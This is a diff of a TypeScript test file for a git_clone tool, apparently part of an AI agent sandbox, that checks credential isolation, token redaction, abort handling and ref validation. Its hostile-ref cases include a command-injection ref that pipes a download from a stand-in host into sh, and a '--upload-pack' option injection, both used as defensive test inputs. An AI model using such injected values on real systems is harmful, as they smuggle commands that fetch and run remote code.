@@ -1,5 +1,7 @@
 import { afterEach, describe, expect, it, vi } from "vitest";
-import type { Executor } from "../../executors/interface.js";
+import { gzipSync } from "node:zlib";
+import { packTar } from "../clone-tar.js";
+import type { ExecResult, Executor } from "../../executors/interface.js";
 import { buildCloneCommand } from "../../executors/git-clone-command.js";
 import { createGitCloneTool, isValidRef, isValidRepo } from "../git-clone.js";
 
@@ -9,6 +11,8 @@ const TOKEN = "ghs_supersecrettoken000000000000000000";
  * Executor stub that records every exec() command and cloneRepo() call, so the
  * assertions below are about exactly what would reach the sandbox.
  */
+const cloneWorkers = new WeakMap<Executor, Executor>();
+
 function stubExecutor() {
   const commands: string[] = [];
   const clones: Array<{ url: string; path: string; ref?: string; password?: string }> = [];
@@ -18,6 +22,7 @@ function stubExecutor() {
     getWorkspacePath: () => "/workspace",
     exec: vi.fn(async (command: string) => {
       commands.push(command);
+      if (command.includes("test -d")) return { stdout: "present\n", stderr: "", code: 0 };
       return { stdout: "abc1234 initial commit", stderr: "", code: 0 };
     }),
     writeFile: vi.fn(async () => {}),
@@ -39,7 +44,34 @@ function stubExecutor() {
       commands.push(command);
     }),
   };
-  return { executor, commands, clones };
+  const source = gzipSync(
+    packTar([
+      { path: "repository", type: "directory" },
+      { path: "repository/.git", type: "directory" },
+    ]),
+  );
+  const worker: Executor = {
+    ...executor,
+    getWorkspacePath: () => "/worker",
+    exec: vi.fn(async (command: string) => ({
+      stdout: command.includes("du -sk")
+        ? "1"
+        : command.includes("wc -c")
+          ? String(source.length)
+          : "",
+      stderr: "",
+      code: 0,
+    })),
+    readFile: vi.fn(async () => source.toString("base64")),
+    destroy: vi.fn(async () => {}),
+  };
+  // Record credentialed clone calls on the private worker, never the session.
+  worker.cloneRepo = executor.cloneRepo;
+  executor.cloneRepo = vi.fn(async () => {
+    throw new Error("Session clone must not receive a credential");
+  });
+  cloneWorkers.set(executor, worker);
+  return { executor, commands, clones, worker };
 }
 
 afterEach(() => vi.unstubAllGlobals());
@@ -59,13 +91,60 @@ function stubTokenFetch() {
 async function run(params: { label: string; repo: string; ref?: string }) {
   const { executor, commands, clones } = stubExecutor();
   stubTokenFetch();
-  const tool = createGitCloneTool("ws_1", "http://ui.test", executor);
+  const tool = createGitCloneTool(
+    "ws_1",
+    "http://ui.test",
+    executor,
+    () => cloneWorkers.get(executor)!,
+  );
   const result = await tool.execute({} as never, params as never);
   const text = result.content.map((c) => ("text" in c ? c.text : "")).join("\n");
   return { text, commands, clones };
 }
 
+/** Clones, fails the git identity step, then answers the checkout check with `check`. */
+async function runWithFailedIdentity(
+  check: (executor: Executor) => Promise<ExecResult>,
+  signal?: AbortSignal,
+) {
+  const { executor } = stubExecutor();
+  const exec = vi.mocked(executor.exec).getMockImplementation()!;
+  vi.mocked(executor.exec).mockImplementation(async (command, options) => {
+    if (command.includes("git config")) return { stdout: "", stderr: "", code: 1 };
+    if (command.includes("test -d")) return check(executor);
+    return exec(command, options);
+  });
+  stubTokenFetch();
+  const result = await createGitCloneTool(
+    "ws_1",
+    "http://ui.test",
+    executor,
+    () => cloneWorkers.get(executor)!,
+  ).execute("call", { label: "clone", repo: "org/repo" }, signal);
+  return result.content.map((c) => ("text" in c ? c.text : "")).join("\n");
+}
+
 describe("ref validation", () => {
+  it("keeps a successful clone usable and surfaces a worker cleanup warning", async () => {
+    const { executor, worker } = stubExecutor();
+    vi.mocked(worker.destroy).mockRejectedValue(new Error("cleanup failed"));
+    stubTokenFetch();
+    const result = await createGitCloneTool(
+      "ws_1",
+      "http://ui.test",
+      executor,
+      () => worker,
+    ).execute("call", { label: "clone", repo: "org/repo" });
+    const text = result.content.map((c) => ("text" in c ? c.text : "")).join("\n");
+    expect(text).toContain("Cloned org/repo");
+    expect(text).toContain("Warning: Clone cleanup was not confirmed");
+    expect(text).not.toContain("Clone failed");
+    expect(executor.exec).toHaveBeenCalledWith(
+      expect.stringContaining("git log -1"),
+      expect.anything(),
+    );
+  });
+
   it.each([
     ['main" ; curl evil.sh | sh ; "', "shell metacharacters"],
     ["--upload-pack=evil", "leading dash is parsed by git as an option"],
@@ -139,6 +218,25 @@ describe("repo validation", () => {
 });
 
 describe("git_clone tool", () => {
+  it("never hands the installation credential to the session executor", async () => {
+    const { executor } = stubExecutor();
+    stubTokenFetch();
+    const tool = createGitCloneTool(
+      "ws_1",
+      "http://ui.test",
+      executor,
+      () => cloneWorkers.get(executor)!,
+    );
+    const result = await tool.execute(
+      {} as never,
+      { label: "x", repo: "traceroot-ai/traceroot" } as never,
+    );
+    expect(JSON.stringify(vi.mocked(executor.cloneRepo).mock.calls)).not.toContain(TOKEN);
+    expect(JSON.stringify(result.content)).toContain("Cloned");
+    expect(JSON.stringify(vi.mocked(executor.exec).mock.calls)).not.toContain(TOKEN);
+    expect(JSON.stringify(vi.mocked(executor.writeFile).mock.calls)).not.toContain(TOKEN);
+  });
+
   it("refuses a hostile ref without touching the sandbox", async () => {
     const { text, clones } = await run({
       label: "x",
@@ -168,11 +266,16 @@ describe("git_clone tool", () => {
 
   it("reports a clone failure with the token redacted", async () => {
     const { executor } = stubExecutor();
-    (executor.cloneRepo as ReturnType<typeof vi.fn>).mockRejectedValueOnce(
+    (cloneWorkers.get(executor)!.cloneRepo as ReturnType<typeof vi.fn>).mockRejectedValueOnce(
       new Error(`fatal: could not read Username for 'https://x-access-token:${TOKEN}@github.com'`),
     );
     stubTokenFetch();
-    const tool = createGitCloneTool("ws_1", "http://ui.test", executor);
+    const tool = createGitCloneTool(
+      "ws_1",
+      "http://ui.test",
+      executor,
+      () => cloneWorkers.get(executor)!,
+    );
     const result = await tool.execute(
       {} as never,
       {
@@ -186,13 +289,88 @@ describe("git_clone tool", () => {
     expect(text).not.toContain(TOKEN);
   });
 
+  it("cancels a pending token request with the turn, before any clone starts", async () => {
+    const { executor, clones } = stubExecutor();
+    const fetchMock = vi.fn(
+      (_url: string, init?: RequestInit) =>
+        new Promise<Response>((_resolve, reject) => {
+          init?.signal?.addEventListener("abort", () => reject(init.signal!.reason));
+        }),
+    );
+    vi.stubGlobal("fetch", fetchMock);
+    const controller = new AbortController();
+
+    const outcome = expect(
+      createGitCloneTool(
+        "ws_1",
+        "http://ui.test",
+        executor,
+        () => cloneWorkers.get(executor)!,
+      ).execute("call", { label: "x", repo: "org/repo" }, controller.signal),
+    ).rejects.toThrow("aborted");
+    await vi.waitFor(() => expect(fetchMock).toHaveBeenCalled());
+    controller.abort();
+
+    await outcome;
+    expect(clones).toHaveLength(0);
+    expect(executor.exec).not.toHaveBeenCalled();
+  });
+
+  it("ends as aborted, not as a failed clone, when the turn stops during the clone", async () => {
+    const { executor } = stubExecutor();
+    const controller = new AbortController();
+    vi.mocked(cloneWorkers.get(executor)!.cloneRepo).mockImplementation(async () => {
+      controller.abort();
+      throw new Error("clone killed");
+    });
+    stubTokenFetch();
+    await expect(
+      createGitCloneTool(
+        "ws_1",
+        "http://ui.test",
+        executor,
+        () => cloneWorkers.get(executor)!,
+      ).execute("call", { label: "x", repo: "org/repo" }, controller.signal),
+    ).rejects.toThrow("aborted");
+  });
+
+  it("rejects an oversized token response and closes an unread error response", async () => {
+    const { executor, clones } = stubExecutor();
+    const clone = () =>
+      createGitCloneTool(
+        "ws_1",
+        "http://ui.test",
+        executor,
+        () => cloneWorkers.get(executor)!,
+      ).execute("call", { label: "x", repo: "org/repo" });
+    vi.stubGlobal(
+      "fetch",
+      vi.fn(async () => new Response(JSON.stringify({ token: "x".repeat(65 * 1024) }))),
+    );
+    await expect(clone()).rejects.toThrow("size limit");
+
+    const cancel = vi.fn();
+    vi.stubGlobal(
+      "fetch",
+      vi.fn(async () => new Response(new ReadableStream({ cancel }), { status: 404 })),
+    );
+    await clone();
+    expect(cancel).toHaveBeenCalled();
+    expect(clones).toHaveLength(0);
+  });
+
   it("returns a clear message when no GitHub App is installed", async () => {
     const { executor, clones } = stubExecutor();
     vi.stubGlobal(
       "fetch",
       vi.fn(async () => new Response("nope", { status: 404 })),
     );
-    const tool = createGitCloneTool("ws_1", "http://ui.test", executor);
+    const tool = createGitCloneTool(
+      "ws_1",
+      "http://ui.test",
+      executor,
+      () => cloneWorkers.get(executor)!,
+    );
     const result = await tool.execute(
       {} as never,
       {
@@ -204,6 +382,271 @@ describe("git_clone tool", () => {
     expect(text).toContain("No GitHub App installed");
     expect(clones).toHaveLength(0);
   });
+
+  it("leaves no credential in the sandbox once the clone is done", async () => {
+    const { executor, clones } = stubExecutor();
+    stubTokenFetch();
+    const tool = createGitCloneTool(
+      "ws_1",
+      "http://ui.test",
+      executor,
+      () => cloneWorkers.get(executor)!,
+    );
+    await tool.execute({} as never, { label: "x", repo: "traceroot-ai/traceroot" } as never);
+    // Only the private clone worker receives the credential; the session receives an archive.
+    expect(clones).toHaveLength(1);
+    expect(clones[0].password).toBe(TOKEN);
+    const execCalls = (executor.exec as ReturnType<typeof vi.fn>).mock.calls;
+    expect(JSON.stringify(execCalls)).not.toContain(TOKEN);
+    expect(
+      JSON.stringify((executor.writeFile as ReturnType<typeof vi.fn>).mock.calls),
+    ).not.toContain(TOKEN);
+    expect(execCalls.map((c) => String(c[0])).join("\n")).not.toMatch(/\bgh\b/);
+  });
+
+  it.each([
+    ["git log", "the commit could not be read"],
+    ["git config", "the git identity could not be set"],
+  ])("keeps a finished clone when %s fails afterwards", async (failing, warning) => {
+    for (const fail of [
+      async () => ({ stdout: "", stderr: "boom", code: 1 }),
+      async () => {
+        throw new Error("sandbox connection lost");
+      },
+    ]) {
+      const { executor } = stubExecutor();
+      const exec = vi.mocked(executor.exec).getMockImplementation()!;
+      vi.mocked(executor.exec).mockImplementation((command, options) =>
+        command.includes(failing) ? fail() : exec(command, options),
+      );
+      stubTokenFetch();
+      const result = await createGitCloneTool(
+        "ws_1",
+        "http://ui.test",
+        executor,
+        () => cloneWorkers.get(executor)!,
+      ).execute("call", { label: "x", repo: "org/repo" });
+      const text = result.content.map((c) => ("text" in c ? c.text : "")).join("\n");
+
+      expect(text).toContain("Cloned org/repo to /workspace/repos/org_repo");
+      expect(text).toContain(`Warning: ${warning}. The checkout is available`);
+      // One failing step must not skip the other.
+      const commands = vi.mocked(executor.exec).mock.calls.map(([command]) => command);
+      for (const step of ["git log", "git config"]) {
+        expect(commands).toContainEqual(expect.stringContaining(step));
+      }
+    }
+  });
+
+  it("reports two failed steps as separate problems", async () => {
+    const { executor } = stubExecutor();
+    const exec = vi.mocked(executor.exec).getMockImplementation()!;
+    vi.mocked(executor.exec).mockImplementation((command, options) =>
+      /git (log|config)/.test(command)
+        ? Promise.resolve({ stdout: "", stderr: "boom", code: 1 })
+        : exec(command, options),
+    );
+    stubTokenFetch();
+    const result = await createGitCloneTool(
+      "ws_1",
+      "http://ui.test",
+      executor,
+      () => cloneWorkers.get(executor)!,
+    ).execute("call", { label: "x", repo: "org/repo" });
+    const text = result.content.map((c) => ("text" in c ? c.text : "")).join("\n");
+
+    expect(text).toContain(
+      "Warning: the commit could not be read. Separately, the git identity could not be set. The checkout is available",
+    );
+  });
+
+  it("does not warn about a clone whose follow-up steps succeed", async () => {
+    const { text } = await run({ label: "x", repo: "org/repo" });
+    expect(text).toContain("Commit: abc1234 initial commit");
+    expect(text).not.toContain("Warning");
+  });
+
+  it("does not vouch for a clone whose sandbox is gone", async () => {
+    const { executor } = stubExecutor();
+    const exec = vi.mocked(executor.exec).getMockImplementation()!;
+    vi.mocked(executor.exec).mockImplementation(async (command, options) => {
+      if (!command.includes("git log")) return exec(command, options);
+      executor.isReady = () => false;
+      throw new Error("The sandbox and its files are gone");
+    });
+    stubTokenFetch();
+    await expect(
+      createGitCloneTool(
+        "ws_1",
+        "http://ui.test",
+        executor,
+        () => cloneWorkers.get(executor)!,
+      ).execute("call", { label: "x", repo: "org/repo" }),
+    ).rejects.toThrow("The sandbox and its files are gone");
+  });
+
+  it("does not vouch for a clone when the container was deleted", async () => {
+    // Docker stays "ready" and reports a missing container as a failed command.
+    const { executor } = stubExecutor();
+    const exec = vi.mocked(executor.exec).getMockImplementation()!;
+    let deleted = false;
+    vi.mocked(executor.exec).mockImplementation(async (command, options) => {
+      if (command.includes("git log")) deleted = true;
+      return deleted
+        ? { stdout: "", stderr: "Error: No such container", code: 1 }
+        : exec(command, options);
+    });
+    stubTokenFetch();
+    const result = await createGitCloneTool(
+      "ws_1",
+      "http://ui.test",
+      executor,
+      () => cloneWorkers.get(executor)!,
+    ).execute("call", { label: "x", repo: "org/repo" });
+    const text = result.content.map((c) => ("text" in c ? c.text : "")).join("\n");
+    expect(text).toContain("Clone failed");
+    expect(text).not.toContain("The checkout is available");
+  });
+
+  it("does not vouch for a clone whose directory is missing", async () => {
+    const text = await runWithFailedIdentity(async () => ({
+      stdout: "missing\n",
+      stderr: "",
+      code: 0,
+    }));
+    expect(text).toContain("Clone failed");
+    expect(text).not.toContain("The checkout is available");
+  });
+
+  it("vouches for a clone whose directory is found", async () => {
+    const text = await runWithFailedIdentity(async () => ({
+      stdout: "present\n",
+      stderr: "",
+      code: 0,
+    }));
+    expect(text).toContain("Cloned org/repo");
+    expect(text).toContain("the git identity could not be set");
+    expect(text).toContain("The checkout is available; do not retry the clone.");
+  });
+
+  it.each([
+    [
+      "times out",
+      "Command timed out after 30s",
+      async () => ({ stdout: "", stderr: "Command timed out after 30s", code: 1 }),
+    ],
+    [
+      "loses its connection",
+      "socket hang up",
+      async () => {
+        throw new Error("socket hang up");
+      },
+    ],
+    [
+      "loses only its own process",
+      "process not found",
+      async () => {
+        throw Object.assign(new Error("process not found"), {
+          statusCode: 404,
+          code: "PROCESS_NOT_FOUND",
+        });
+      },
+    ],
+  ])("keeps the clone when the checkout check %s", async (_, reason, check) => {
+    const text = await runWithFailedIdentity(check);
+    expect(text).toContain("Cloned org/repo");
+    expect(text).not.toContain("Clone failed");
+    expect(text).toContain("the git identity could not be set");
+    expect(text).toContain("Check that /workspace/repos/org_repo exists before cloning again");
+    expect(text).toContain(reason);
+    expect(text).not.toContain("The checkout is available");
+  });
+
+  it("does not vouch for a clone when the sandbox goes during the checkout check", async () => {
+    await expect(
+      runWithFailedIdentity(async (executor) => {
+        executor.isReady = () => false;
+        throw new Error("The sandbox and its files are gone");
+      }),
+    ).rejects.toThrow("The sandbox and its files are gone");
+  });
+
+  it.each(["statusCode", "status"])("fails the call on a deleted sandbox (%s)", async (field) => {
+    // These executors stay "ready" after the provider deletes their sandbox.
+    const { executor } = stubExecutor();
+    const exec = vi.mocked(executor.exec).getMockImplementation()!;
+    let deleted = false;
+    vi.mocked(executor.exec).mockImplementation(async (command, options) => {
+      if (command.includes("git log")) deleted = true;
+      if (!deleted) return exec(command, options);
+      throw Object.assign(new Error("sandbox sbx-1 not found"), { [field]: 404 });
+    });
+    stubTokenFetch();
+    await expect(
+      createGitCloneTool(
+        "ws_1",
+        "http://ui.test",
+        executor,
+        () => cloneWorkers.get(executor)!,
+      ).execute("call", { label: "x", repo: "org/repo" }),
+    ).rejects.toThrow("sandbox sbx-1 not found");
+  });
+
+  it.each(["git log", "git config"])(
+    "keeps the clone when the provider has only forgotten %s",
+    async (forgotten) => {
+      const { executor } = stubExecutor();
+      const exec = vi.mocked(executor.exec).getMockImplementation()!;
+      vi.mocked(executor.exec).mockImplementation(async (command, options) => {
+        if (!command.includes(forgotten)) return exec(command, options);
+        throw Object.assign(new Error("exec not found"), { status: 404, code: "NOT_FOUND" });
+      });
+      stubTokenFetch();
+      const result = await createGitCloneTool(
+        "ws_1",
+        "http://ui.test",
+        executor,
+        () => cloneWorkers.get(executor)!,
+      ).execute("call", { label: "x", repo: "org/repo" });
+      const text = result.content.map((c) => ("text" in c ? c.text : "")).join("\n");
+      expect(text).toContain("Cloned org/repo");
+      expect(text).toContain("The checkout is available; do not retry the clone.");
+    },
+  );
+
+  it("gives every step after the clone a time limit and the turn's signal", async () => {
+    const { executor } = stubExecutor();
+    const exec = vi.mocked(executor.exec).getMockImplementation()!;
+    vi.mocked(executor.exec).mockImplementation(async (command, options) =>
+      command.includes("git config") ? { stdout: "", stderr: "", code: 1 } : exec(command, options),
+    );
+    stubTokenFetch();
+    const { signal } = new AbortController();
+    await createGitCloneTool(
+      "ws_1",
+      "http://ui.test",
+      executor,
+      () => cloneWorkers.get(executor)!,
+    ).execute("call", { label: "x", repo: "org/repo" }, signal);
+    for (const step of ["git log", "git config", "test -d"]) {
+      const call = vi.mocked(executor.exec).mock.calls.find(([command]) => command.includes(step));
+      expect(call?.[1]).toMatchObject({ timeout: 30, signal });
+    }
+  });
+
+  it.each(["returns a failed command", "throws"])(
+    "ends the call when the turn is stopped and the check %s",
+    async (how) => {
+      const turn = new AbortController();
+      await expect(
+        runWithFailedIdentity(async () => {
+          turn.abort(new Error("turn stopped"));
+          if (how === "throws") throw new Error("Command aborted");
+          return { stdout: "", stderr: "", code: 1 };
+        }, turn.signal),
+      ).rejects.toThrow("turn stopped");
+    },
+  );
 
   it("never puts the token in a shell command", async () => {
     const { commands } = await run({ label: "x", repo: "traceroot-ai/traceroot", ref: "main" });
